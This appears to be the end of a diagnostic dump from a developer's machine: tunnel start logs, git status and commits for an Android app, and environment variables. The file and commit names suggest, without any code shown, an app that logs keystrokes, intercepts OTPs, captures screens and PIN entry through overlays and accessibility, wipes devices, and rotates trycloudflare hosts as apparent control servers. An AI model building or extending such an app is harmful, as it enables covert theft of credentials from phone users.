+[01:09:08]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:09:08] abrindo quick tunnel
+[01:10:00] quick tunnel nao respondeu
+[01:10:09] funnel nao respondeu
+[01:10:09]    
+[01:10:10]    https://srv-01.taild5d6cf.ts.net/
+[01:10:10]    |-- proxy http://127.0.0.1:8080
+[01:10:10]    
+[01:10:10]    Funnel started and running in the background.
+[01:10:10]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:10:10] abrindo quick tunnel
+[01:11:01] quick tunnel nao respondeu
+[01:11:09] funnel nao respondeu
+[01:11:09]    
+[01:11:09]    https://srv-01.taild5d6cf.ts.net/
+[01:11:10]    |-- proxy http://127.0.0.1:8080
+[01:11:10]    
+[01:11:10]    Funnel started and running in the background.
+[01:11:10]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:11:10] abrindo quick tunnel
+
+========================================================================
+== 13. GIT
+========================================================================
+-- branch: fix-entrada
+-- status:
+M __pycache__/server.cpython-315.pyc
+ M app/build.gradle
+ M app/src/main/AndroidManifest.xml
+ D app/src/main/java/com/aval/seg/ScreenSvc.java
+ M app/src/main/java/com/eloeeducacao/Cfg.java
+ M app/src/main/java/com/eloeeducacao/Cmd.java
+ M app/src/main/java/com/eloeeducacao/KeySvc.java
+ M app/src/main/java/com/eloeeducacao/Modo.java
+ M app/src/main/java/com/eloeeducacao/NetSvc.java
+ M app/src/main/java/com/eloeeducacao/OtpSvc.java
+ M app/src/main/java/com/eloeeducacao/Ov.java
+ M app/src/main/java/com/eloeeducacao/Pinta.java
+ M app/src/main/java/com/eloeeducacao/Proj.java
+ D app/src/main/java/com/eloeeducacao/Pulso.java
+ M app/src/main/java/com/eloeeducacao/ScreenSvc.java
+ M app/src/main/java/com/eloeeducacao/Util.java
+ M app/src/main/res/xml/acc.xml
+ M cofre.jsonl
+ M server.py
+ M servir.ps1
+ M tunel.ps1
+?? _dump.md
+?? _faltando.md
+?? app/src/main/java/com/eloeeducacao/Cfg.java.bakfix2
+?? app/src/main/java/com/eloeeducacao/Cmd.java.bakfix2
+?? app/src/main/java/com/eloeeducacao/NetSvc.java.bakfix2
+?? diag.py
+?? host.bak
+?? instalar-url.txt
+?? patch.ps1
+?? token.txt
+?? tunel-agora.ps1
+-- ultimos commits:
+933e057 host fixo
+3ed2eef host srv-01.taild5d6cf.ts.net
+1dc60a9 host valuable-permission-thinkpad-glasses.trycloudflare.com
+a950e37 host exam-tribe-aggregate-kilometers.trycloudflare.com
+d67e6af v1.5.3: manifest restaurado, admin.xml, wipe, mapa em todas as janelas
+fce32e7 mapa de palavras em todas as janelas, overlay translucido, permissoes, admin/wipe, v1.5.3
+633960b cofre: resolucao do conflito e merge union
+7ee90bf cofre: aplica stash
+5f8ccd4 cofre: captura pinEntry 0e3d3f
+9cd556f host falls-pavilion-implementation-convert.trycloudflare.com
+
+========================================================================
+== 14. VARIAVEIS DE AMBIENTE RELEVANTES
+========================================================================
+CHROME_CRASHPAD_PIPE_NAME=\\.\pipe\crashpad_8824_TNAOMILUPGGYRUPJ
+GIT_ASKPASS=c:\Users\thave\AppData\Roaming\Code\User\globalStorage\vscode.git\askpass\70789581cae28aa7\askpass.sh
+JAVA_HOME=C:\Program Files\Eclipse Adoptium\jdk-17.0.21.10002-hotspot
+PYTHONSTARTUP=c:\Users\thave\AppData\Roaming\Code\User\workspaceStorage\d3f9ec4aced8314a46e2d12d22a9f554\ms-python.python\pythonrc.py
+VSCODE_GIT_ASKPASS_EXTRA_ARGS=
+VSCODE_GIT_ASKPASS_MAIN=c:\Users\thave\AppData\Roaming\Code\User\globalStorage\vscode.git\askpass\70789581cae28aa7\askpass-main.js
+VSCODE_GIT_ASKPASS_NODE=C:\Users\thave\AppData\Local\Programs\Microsoft VS Code\Code.exe
+VSCODE_GIT_IPC_HANDLE=\\.\pipe\vscode-git-8499aec17a-sock
+VSCODE_JAVA_EXEC=c:\Users\thave\.vscode\extensions\redhat.java-1.59.0-win32-x64\jre\25.0.5.1-win32-x86_64\bin\java
+VSCODE_PYTHON_AUTOACTIVATE_GUARD=1
+
+========================================================================
+== 15. RESUMO
+========================================================================
+arquivos: 124 | .py: 4 | erros de sintaxe: 0 | modulos ausentes: 0 | apks: 1 | logs: 5
